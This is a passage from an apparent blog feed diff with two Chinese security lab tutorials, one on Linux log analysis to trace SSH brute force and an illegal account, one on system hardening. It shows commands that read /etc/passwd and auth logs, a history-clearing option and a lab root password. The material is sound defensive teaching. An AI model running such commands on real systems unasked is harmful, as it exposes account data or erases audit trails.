+<p>-n：数字排序，将每行看做一个整数，并按从小到大的顺序排序。
+-r：将结果倒序输出，即从大到小排序。
+-u：对结果去重，去除重复的行。
+-t：指定字段分隔符，默认情况下是制表符（Tab），使用-t选项可以指定其他字符作为字段分隔符。
+-k：用于指定按照哪个字段进行排序。
+-o：后面跟上一个文件名，表示排序后的结果将被写入该文件中。如果没有指定-o选项，则排序结果会被输出到标准输出流中。</p>
+</blockquote>
+<ul>
+<li>history：将最近在当前终端会话中执行过的命令列表显示在屏幕上，每个命令都带有一个唯一的编号</li>
+</ul>
+<blockquote>
+<p>history n：显示最近的n个命令记录，例如“history 10”将会列出最近执行过的10个命令。
+history -c：清除所有已经存储的历史命令记录。
+history | grep “keyword”：搜索包含指定关键词的历史命令，例如，“history | grep ‘ls’”将会查找所有历史记录里面包含有“ls”的命令。</p>
+</blockquote>
+<ul>
+<li>“|” 是Linux中常用的管道符号，它可以将一个命令的输出结果作为另一个命令的输入数据。这种机制使得用户可以通过简单的组合多个命令来完成更为复杂的任务，从而提高了工作效率。</li>
+<li>!n：执行历史命令列表中的第n个命令，其中n是历史命令编号。例如，输入“!5”将再次执行历史命令列表中的第五个命令。</li>
+<li>userdel 命令用于在 Linux 系统中删除用户账号。它可以使用以下参数进行操作：</li>
+</ul>
+<blockquote>
+<p>-r：在删除用户时，同时删除该用户的主目录以及与该用户相关的所有文件和目录。
+-f：在删除用户时，强制删除该用户账号并忽略对该用户的其它限制条件。请注意，这可能会导致数据丢失或系统不稳定。</p>
+</blockquote>
+<h3 id="2-常见的日志文件">2. 常见的日志文件。</h3><table>
+  <thead>
+      <tr>
+          <th>日志文件</th>
+          <th>说明</th>
+      </tr>
+  </thead>
+  <tbody>
+      <tr>
+          <td>/var/log/cron</td>
+          <td>记录了系统定时任务相关的日志</td>
+      </tr>
+      <tr>
+          <td>/var/log/dmesg</td>
+          <td>记录了系统在开机时内核自检的信息，也可以使用dmesg命令直接查看内核自检信息</td>
+      </tr>
+      <tr>
+          <td>/var/log/message</td>
+          <td>记录系统重要信息的日志。这个日志文件中会记录Linux系统的绝大多数重要信息，如果系统出现问题时，首先要检查的就应该是这个日志文件</td>
+      </tr>
+      <tr>
+          <td>/var/log/btmp</td>
+          <td>记录错误登录日志，这个文件是二进制文件，不能直接vi查看，而要使用lastb命令查看</td>
+      </tr>
+      <tr>
+          <td>/var/log/lastlog</td>
+          <td>记录系统中所有用户最后一次登录时间的日志，这个文件是二进制文件，不能直接vi查看，而要使用lastlog命令查看</td>
+      </tr>
+      <tr>
+          <td>/var/log/wtmp</td>
+          <td>永久记录所有用户的登录、注销信息，同时记录系统的启动、重启、关机事件。同样这个文件也是一个二进制文件，不能直接vi查看，而需要使用last命令来查看</td>
+      </tr>
+      <tr>
+          <td>/var/log/secure</td>
+          <td>记录验证和授权方面的信息，只要涉及账号和密码的程序都会记录，比如SSH登录、su切换用户、sudo授权，甚至添加用户和修改用户密码都会记录在这个日志文件中</td>
+      </tr>
+  </tbody>
+</table>
+<h2 id="实验原理">【实验原理】</h2><p>Linux系统拥有非常灵活和强大的日志功能，可以保存几乎所有的操作记录，若受到攻击者的入侵，运维人员可以从中检索出需要的信息，比如使用cat /var/log/secure命令查看验证和授权方面的信息、使用lastlog命令查看所有用户最后一次登录的信息、使用lastb命令查看错误登录信息。运维人员根据检索出的信息，综合判断事件是否发生，并从发生的情况推断出其他行为。
+因此学习shell命令对分析日志起到了重要作用，主要使用命令有grep、awk（awk：处理文本文件的语言，是一个强大的文本分析工具）、history等。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：Centos 7一台。</li>
+</ul>
+<h2 id="实验目标">【实验目标】</h2><p>掌握查找linux服务器中非法创建的账户的方法</p>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-对系统日志进行分析">1. 对系统日志进行分析</h3><p>（1）打开centos7，找到桌面的终端并点击打开，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-4fc1217f85d9.webp">
+    <img src="/images/emergency/em-4fc1217f85d9.webp"
+         alt="使用 Shell 命令进行 Linux 日志分析：1. 对系统日志进行分析 配图 1"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="1440" height="1046"/>
+</a></p>
+<p>（2）由于/var/log/secure文件中能够记录用户登录行为和身份验证过程，以及所有远程SSH连接过该服务器的用户IP地址和时间，所以首先在终端中执行cat /var/log/secure命令查看该日志文件，判断是否有用户登录行为和身份验证。发现在短时间内出现大量的主机：192.168.1.54进行了远程ssh登录失败事件，说明有人破解账户密码，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-c373a802d494.webp">
+    <img src="/images/emergency/em-c373a802d494.webp"
+         alt="使用 Shell 命令进行 Linux 日志分析：1. 对系统日志进行分析 配图 2"
+         
+         loading="lazy" decoding="async" width="1440" height="774"/>
+</a></p>
+<p>（3）使用grep命令，过滤一下该日志文件中是否存在su操作，执行cat /var/log/secure | grep su命令后，发现该日志中记录了root和hacker两个用户进行了用户切换操作。如图所示。</p>
+<blockquote>
+<p>su是“切换用户”的缩写，是Linux系统中的一个非常重要和常用的命令。其主要作用是让当前用户在不注销当前会话的情况下切换到另一个用户，并继承该用户的环境变量和权限。
+在使用su命令时，需要将目标用户的用户名作为su命令的参数执行，例如 su hacker。通过正确输入目标用户的密码或者已获取管理员（root）用户权限后，当前用户就可以切换到目标用户，获得该用户的访问权限并使用其资源。</p>
+</blockquote>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-5b5080a18da3.webp">
+    <img src="/images/emergency/em-5b5080a18da3.webp"
+         alt="使用 Shell 命令进行 Linux 日志分析：1. 对系统日志进行分析 配图 3"
+         
+         loading="lazy" decoding="async" width="1440" height="469"/>
+</a></p>
+<p>（4）再进一步查看/var/log/cron文件排查在系统中计划执行的所有脚本或命令何时启动、何时停止以及执行结果情况。这有助于管理者及时发现计划任务是否正常执行并且及时排查计划任务中可能出现的异常。执行cat /var/log/cron |grep ‘(/’ |more命令查看系统定时任务启动记录，并无发现有异常记录。如图所示。</p>
+<blockquote>
+<p>cat /var/log/cron：这部分命令用于显示位于 /var/log 目录下的 cron 日志文件内容。
+grep ‘(/’：这部分命令用于过滤日志内容。这里使用 grep 来过滤出包含 ‘(’ 和 ‘/’ 字符的行。这些字符通常表示这一行是一个计划任务，比如：/path/to/script.sh。
+|more：这部分命令会逐页显示</p>
+</blockquote>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-97bc8845caa5.webp">
+    <img src="/images/emergency/em-97bc8845caa5.webp"
+         alt="使用 Shell 命令进行 Linux 日志分析：1. 对系统日志进行分析 配图 4"
+         
+         loading="lazy" decoding="async" width="1440" height="1118"/>
+</a></p>
+<p>（5）执行lastb命令查询登录错误日志，如图所示。</p>
+<blockquote>
+<p>执行lastb命令可以列出系统上的所有失败的登录尝试记录，包括时间戳、IP地址、用户名和终端等信息。</p>
+</blockquote>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-6724180a95b6.webp">
+    <img src="/images/emergency/em-6724180a95b6.webp"
+         alt="使用 Shell 命令进行 Linux 日志分析：1. 对系统日志进行分析 配图 5"
+         
+         loading="lazy" decoding="async" width="1368" height="1252"/>
+</a></p>
+<p>（6）此时看到root账户在短时间内出现了大量的错误日志，可能遭到了暴力破解，接下来来统计下账户被探测了多少次。执行命令lastb |awk ‘{print $1}’ | sort | uniq –c | sort –nr命令可以看到root账户被猜解了1181次，同时还有其他的账户被暴力破解，如图所示。</p>
+<blockquote>
+<p>使用lastb命令列出系统上所有的登录失败记录；
+使用awk提取出每条记录中的第1个字段（即用户名）；
+使用sort命令按照字母顺序排序；
+使用uniq -c命令统计每个用户名出现的次数；
+使用sort -nr命令按照出现次数倒序排列并输出结果。</p>
+</blockquote>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-e699b979dbbf.webp">
+    <img src="/images/emergency/em-e699b979dbbf.webp"
+         alt="使用 Shell 命令进行 Linux 日志分析：1. 对系统日志进行分析 配图 6"
+         
+         loading="lazy" decoding="async" width="1363" height="501"/>
+</a>查看账户最后登录信息，如图所示。</p>
+<blockquote>
+<p>使用lastlog命令查看记录系统中所有用户最后一次登录时间的日志（/var/log/lastlog），这个文件是二进制文件，不能直接vi查看，而要使用lastlog命令查看。</p>
+</blockquote>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-c5be3fa9bd0f.webp">
+    <img src="/images/emergency/em-c5be3fa9bd0f.webp"
+         alt="使用 Shell 命令进行 Linux 日志分析：1. 对系统日志进行分析 配图 7"
+         
+         loading="lazy" decoding="async" width="1386" height="1071"/>
+</a></p>
+<p>（8）可以看出test账户在2023年5月23日登录过，IP是192.168.1.129，运行grep “Accepted” /var/log/secure | awk ‘{print $9,$11}’ | sort | uniq -c | sort –nr命令查看所有登录成功事件，如图所示。</p>
+<blockquote>
+<p>从/var/log/secure文件中获取所有包含&quot;Accepted&quot;的行，并通过管道 | 将其输出到下一个命令awk进行处理。
+在awk命令中，对每一行按空格进行分隔，然后将第9个和第11个字段（通常为IP地址和时间戳）提取出来，并通过管道将其输出到下一个命令sort进行排序。
+在sort命令中，将输入的记录行按照字典顺序排序。由于IP地址相同的行往往会被认为是同一个来源，因此最后再通过管道将所有重复的行合并成一行，并在前面加上该行出现的次数。
+最后，使用sort命令的-nr参数按行出现次数倒序排列整个输出结果。</p>
+</blockquote>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-603e6c269029.webp">
+    <img src="/images/emergency/em-603e6c269029.webp"
+         alt="使用 Shell 命令进行 Linux 日志分析：1. 对系统日志进行分析 配图 8"
+         
+         loading="lazy" decoding="async" width="1440" height="251"/>
+</a></p>
+<p>（9）可以看出多个IP地址对root，test账户进行了登录，说明密码已经不安全，因此需要修改账户密码。执行passwd root 命令修改密码，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-eaad7d4c2c92.webp">
+    <img src="/images/emergency/em-eaad7d4c2c92.webp"
+         alt="使用 Shell 命令进行 Linux 日志分析：1. 对系统日志进行分析 配图 9"
+         
+         loading="lazy" decoding="async" width="1440" height="168"/>
+</a></p>
+<p>（10）执行grep “Failed password for invalid” /var/log/secure | awk ‘{print $13}’ | sort | uniq -c | sort –nr命令检查登录错误的用户记录，如图所示。可以看到192.168.1.222有1357次登录错误记录，192.168.1.54有2008次，192.168.1.19有834次，这时可以确定确认该服务被暴力破解了。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-2d74d14ac742.webp">
+    <img src="/images/emergency/em-2d74d14ac742.webp"
+         alt="使用 Shell 命令进行 Linux 日志分析：1. 对系统日志进行分析 配图 10"
+         
+         loading="lazy" decoding="async" width="1440" height="97"/>
+</a></p>
+<h3 id="2-查找账户并删除">2. 查找账户并删除</h3><p>（1）执行grep “useradd” /var/log/secure命令过滤出来/var/log/secure中的含有“useradd”操作的事件，可以发现新增了一个账户hacker，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-4db840792f80.webp">
+    <img src="/images/emergency/em-4db840792f80.webp"
+         alt="使用 Shell 命令进行 Linux 日志分析：2. 查找账户并删除 配图 11"
+         
+         loading="lazy" decoding="async" width="1440" height="79"/>
+</a></p>
+<p>（2）执行cat /etc/passwd | grep hacker命令查看passwd文件中hacker账户，并执行userdel -r hacker命令删除该账户，如图所示。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-09fad4e9ee65.webp">
+    <img src="/images/emergency/em-09fad4e9ee65.webp"
+         alt="使用 Shell 命令进行 Linux 日志分析：2. 查找账户并删除 配图 12"
+         
+         loading="lazy" decoding="async" width="970" height="193"/>
+</a></p>
+<h3 id="3-对系统进行排查">3. 对系统进行排查</h3><p>（1）输入history命令检查操作系统命令执行记录，执行history |grep ‘install’ 命令发现存在安装程序的记录，需要排查安装了什么文件，如图所示。</p>
+<blockquote>
+<p>将历史记录通过管道传递给grep命令，并在其中使用正则表达式查找所有包含字符串“install”的行，最后打印出来。
+“history”用于显示当前用户已输入过的命令列表（命令历史记录）。
+“|”表示管道，允许将一个命令的输出作为另一个命令的输入。
+“grep”用于在输入中搜索指定模式的文本，并把符合条件的行打印出来。</p>
+</blockquote>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-06a7b1230020.webp">
+    <img src="/images/emergency/em-06a7b1230020.webp"
+         alt="使用 Shell 命令进行 Linux 日志分析：3. 对系统进行排查 配图 13"
+         
+         loading="lazy" decoding="async" width="999" height="445"/>
+</a></p>
+<p>（2）因安装的记录在39行，执行history | more命令查看39行上下其他命令；发现安装了rkhunter程序，如图所示。</p>
+<blockquote>
+<p>命令“history”用于显示当前用户已输入过的命令列表（命令历史记录）。
+竖杠符号“|”表示管道，允许将一个命令的输出作为另一个命令的输入。
+命令“more”用于按页查看长篇文本，并可以使用空格键向下翻页、使用“q”键退出。
+将历史记录通过管道传递给more命令，以方便地查看所有之前输入的命令。当历史记录过长时，可以使用这个命令逐页查看，避免信息过载和滚动屏幕不方便的问题。</p>
+</blockquote>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-560490345c5d.webp">
+    <img src="/images/emergency/em-560490345c5d.webp"
+         alt="使用 Shell 命令进行 Linux 日志分析：3. 对系统进行排查 配图 14"
+         
+         loading="lazy" decoding="async" width="1113" height="1173"/>
+</a></p>
+<p>（3）经排查，rkhunter程序对linux服务器系统没有危害。</p>
+<blockquote>
+<p>RKHunter工具
+RKHunter是专业检测系统是否感染rootkit的工具，通过执行一系列脚本来确定服务器是否感染rootkit。RKHunter可以做到：
+MD5校验，检测文件是否有改动；
+检测rootkit使用的二进制和系统工具文件；
+检测特洛伊木马程序特征码；
+检测常用程序的文件属性是否正常；
+检测系统相关测试；
+检测隐藏文件；
+检测可以的核心模块LKM；
+检测系统已启动的监听端口。</p>
+</blockquote>
+<h2 id="实验结果">【实验结果】</h2><p>通过对linux服务器系统日志的分析，找到在系统非法创建的用户并进行删除。</p>
+<h2 id="实验思考">【实验思考】</h2><p>如何查看Linux系统中某个用户的登录记录？</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>Linux 系统安全加固实验</title>
+      <link>https://yuexuan521.github.io/zh/posts/linux%E7%B3%BB%E7%BB%9F%E5%AE%89%E5%85%A8%E5%8A%A0%E5%9B%BA%E5%AE%9E%E9%AA%8C/</link>
+      <pubDate>Thu, 19 Mar 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/linux%E7%B3%BB%E7%BB%9F%E5%AE%89%E5%85%A8%E5%8A%A0%E5%9B%BA%E5%AE%9E%E9%AA%8C/</guid>
+      <description>围绕账号、权限、SSH、服务与日志审计，完成 Linux 服务器安全基线加固。</description>
+      <content:encoded><![CDATA[<blockquote>
+<p>注：本文部分配图在原始文档或实验环境中已不可用，仅保留可用的本地配图与文字。</p>
+</blockquote>
+<h2 id="实验目的">【实验目的】</h2><p>通过本实验，使学生掌握对Linux系统进行安全加固的方法。</p>
+<h2 id="知识点">【知识点】</h2><p>安全加固是指根据专业安全评估结果，制定相应的系统加固方案。针对不同目标系统，通过打补丁、修改安全配置、增加安全机制等方法，合理地进行安全性的加强。其主要目的是减少信息系统自身的脆弱性，从而降低系统遭受的安全风险。</p>
+<h2 id="实验原理">【实验原理】</h2><p>针对Linux系统的攻击方式主要包括：口令破解、服务漏洞利用、权限提升、木马后门、rootkit、物理攻击、痕迹清理等。针对这些攻击方式，给出相应的安全加固方法，减少Linux系统自身的脆弱性，并提高抵御攻击的能力。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>操作系统：CentOS 7 x64</li>
+</ul>
+<h2 id="实验目标">【实验目标】</h2><p>通过对Linux系统从防口令破解、防服务漏洞、防权限提升、防木马后门、防痕迹清理、防物理攻击方面进行安全加固操作，提升Linux系统的安全性。</p>
+<h2 id="实验步骤">【实验步骤】</h2><p>登录操作系统，用户名/口令：root/123456。</p>
+<h3 id="1防口令破解">1.防口令破解</h3><h4 id="1限定口令长度和复杂度">（1）限定口令长度和复杂度</h4><p>加固要求：设置口令策略，满足长度和复杂度要求。要求长度8位以上，口令中包含大写字母、小写字母、数字、特殊字符，每种字符至少一个。</p>
+<p>加固方法：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">authconfig --passminlen=8 --update  //限制口令最短8位
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">authconfig --passminclass=4 --update  //限制口令至少包含4种字符
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">--update：这个选项告诉authconfig命令在修改配置后立即更新系统设置，包括生成必要的配置文件（如/etc/pam.d/system-auth）并重新加载PAM（Pluggable Authentication Modules，可插拔认证模块）配置，使得新的密码策略立即生效，无需重启系统。
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-818c1e9d32ca.webp">
+    <img src="/images/emergency/em-818c1e9d32ca.webp"
+         alt="Linux 系统安全加固实验：（1）限定口令长度和复杂度 配图 1"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="925" height="381"/>
+</a></p>
+<h4 id="2口令生存周期">（2）口令生存周期</h4><p>加固要求：限制口令的最长使用期限为90天，口令的最短使用期限为3天，口令到期前15天发出警告。</p>
+<p>加固方法：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">vi /etc/login.defs  //编辑文件，修改文件内容
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>修改设置如下：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">PASS_MAX_DAYS为90、PASS_MIN_DAYS为3、PASS_WARN_AGE为15。
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>保存退出。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-13126809c91a.webp">
+    <img src="/images/emergency/em-13126809c91a.webp"
+         alt="Linux 系统安全加固实验：（2）口令生存周期 配图 2"
+         
+         loading="lazy" decoding="async" width="1225" height="406"/>
+</a></p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-e921848e43ec.webp">
+    <img src="/images/emergency/em-e921848e43ec.webp"
+         alt="Linux 系统安全加固实验：（2）口令生存周期 配图 3"
+         
+         loading="lazy" decoding="async" width="895" height="238"/>
+</a></p>
+<h4 id="3设置登录失败锁定">（3）设置登录失败锁定</h4><p>加固要求：用户远程登录验证连续超过5次失败的，锁定账号30分钟。</p>
+<p>加固方法：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">//修改配置文件，在#%PAM-1.0的下面一行，即第二行添加内容。
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">vim /etc/pam.d/sshd
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">auth required pam_tally2.so deny=5 
+</span></span><span class="line"><span class="cl">unlock_time=1800 even_deny_root 
+</span></span><span class="line"><span class="cl">root_unlock_time=1800
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">//
+</span></span><span class="line"><span class="cl">auth: 指明这是认证阶段的模块。
+</span></span><span class="line"><span class="cl">required: 表示这个模块的结果是必需的。如果该模块失败，那么整体认证将失败，除非有其他模块覆盖这个结果（比如使用sufficient关键字的模块）。
+</span></span><span class="line"><span class="cl">pam_tally2.so: 是PAM的一个模块，用于跟踪认证尝试的失败次数，并根据配置实施锁定策略。tally2意味着这是第二个版本的计数模块，相较于tally有更多功能和灵活性。
+</span></span><span class="line"><span class="cl">接下来的参数是针对pam_tally2模块的设置：
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">deny=5: 如果某个用户（包括root用户，因为后面有even_deny_root）连续失败认证达到5次，则该用户将被锁定，无法再进行登录尝试。
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">unlock_time=1800: 设定自动解锁的时间，单位是秒。这里设置为1800秒，即30分钟后，用户尝试登录的计数器将被重置，允许用户再次尝试登录。
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">even_deny_root: 这个参数表明上述的失败次数限制和锁定规则同样适用于root用户，即使对于系统管理员账户也不给予特殊豁免。
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">root_unlock_time=1800: 特别为root用户设定的解锁时间，这里也是1800秒。虽然与全局的unlock_time重复，但强调了即使是root账户，其锁定状态也会在同样的30分钟后解除。
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>保存退出。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-953624acaa3a.webp">
+    <img src="/images/emergency/em-953624acaa3a.webp"
+         alt="Linux 系统安全加固实验：（3）设置登录失败锁定 配图 4"
+         
+         loading="lazy" decoding="async" width="1437" height="168"/>
+</a></p>
+<p>在服务器上查看锁定情况</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-e01ffd3851f5.webp">
+    <img src="/images/emergency/em-e01ffd3851f5.webp"
+         alt="Linux 系统安全加固实验：（3）设置登录失败锁定 配图 5"
+         
+         loading="lazy" decoding="async" width="801" height="94"/>
+</a></p>
+<h4 id="4处理弱口令账户">（4）处理弱口令账户</h4><p>加固要求：当前user1用户的口令为弱口令，修改该口令，使其符合长度和复杂性要求。
+加固方法：passwd user1 //为用户设置强壮的口令。</p>
+<p>为用户设置强壮的口令</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-03c10748bf24.webp">
+    <img src="/images/emergency/em-03c10748bf24.webp"
+         alt="Linux 系统安全加固实验：（4）处理弱口令账户 配图 6"
+         
+         loading="lazy" decoding="async" width="703" height="205"/>
+</a></p>
+<h4 id="5处理与系统运行维护无关的账户">（5）处理与系统运行维护无关的账户</h4><p>加固要求：系统存在与系统运行、维护工作无关的账户，名为test，将其锁定。</p>
+<p>加固方法：usermod -L test //锁定账户</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">usermod: 命令本身，用于修改用户账户的各种属性，如用户名、主目录、登录Shell等。
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">-L: 这是一个选项，用于锁定用户账户。当对某个用户执行 usermod -L 时，系统会将该用户的密码条目修改为一个特殊的锁定值，这实际上并不改变用户的密码，但会导致任何密码验证尝试失败，从而阻止该用户登录系统。对于锁定的账户，即使用户知道正确的密码也无法登录。
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">除了 -L 参数外，usermod 命令还支持许多其他有用的参数，以下是一些常见的选项：
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">-l new_username: 更改用户的登录名（用户名）为 new_username。
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">-U: 解锁用户账户。与 -L 相反，此选项可以解锁一个之前被锁定的用户账户，使其能够正常登录。
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">-a -G group1,group2,...: 将用户添加到附加组中，不替换现有的附加组成员资格。-a 表示追加，-G 后面跟着用逗号分隔的组名列表。
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">-s shell: 更改用户的登录Shell为 shell 指定的Shell程序。
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">-d home_dir: 修改用户的家目录到 home_dir 指定的路径。
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">-e date: 设置账户的过期日期。date 应该是YYYY-MM-DD格式。
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">-c comment: 修改用户账户的备注字段（通常用于存放用户的真实姓名或描述信息）。
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-4fc2fd15dab3.webp">
+    <img src="/images/emergency/em-4fc2fd15dab3.webp"
+         alt="Linux 系统安全加固实验：（5）处理与系统运行维护无关的账户 配图 7"
+         
+         loading="lazy" decoding="async" width="849" height="109"/>
+</a></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">passwd -S test 是一个Linux命令，用于查询用户 test 的密码状态。这里的 -S 参数是大写的&#34;S&#34;，用于显示指定用户的密码状态信息。
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">输出的各个字段含义如下：
+</span></span><span class="line"><span class="cl">用户名 (test): 这是查询的用户账户名。
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">密码状态标志:
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">P: 表示密码已被设置，并且账户可用。
+</span></span><span class="line"><span class="cl">L: 表示账户被锁定，用户无法登录。
+</span></span><span class="line"><span class="cl">NP: 表示没有密码，用户不能通过密码登录（通常配合其他认证方式使用）。
+</span></span><span class="line"><span class="cl">LK: 密码被锁定，类似于 L，但特指密码本身被锁定，而不是账户。
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h3 id="2防服务漏洞">2.防服务漏洞</h3><h4 id="1更改ssh服务端口">（1）更改SSH服务端口</h4><p>加固要求：更改SSH服务的监听端口为2222。</p>
+<p>加固方法：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">vi /etc/ssh/sshd_config  //编辑配置文件
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>取消Port行的注释，将Port的值从22修改为2222，保存退出。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-7b1f96863152.webp">
+    <img src="/images/emergency/em-7b1f96863152.webp"
+         alt="Linux 系统安全加固实验：（1）更改SSH服务端口 配图 8"
+         
+         loading="lazy" decoding="async" width="1123" height="252"/>
+</a></p>
+<p>把新的Port口告诉SELinux。命令如下：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">semanage port -a -t ssh_port_t -p tcp 2222
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">systemctl restart sshd  //重启SSH服务
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">//
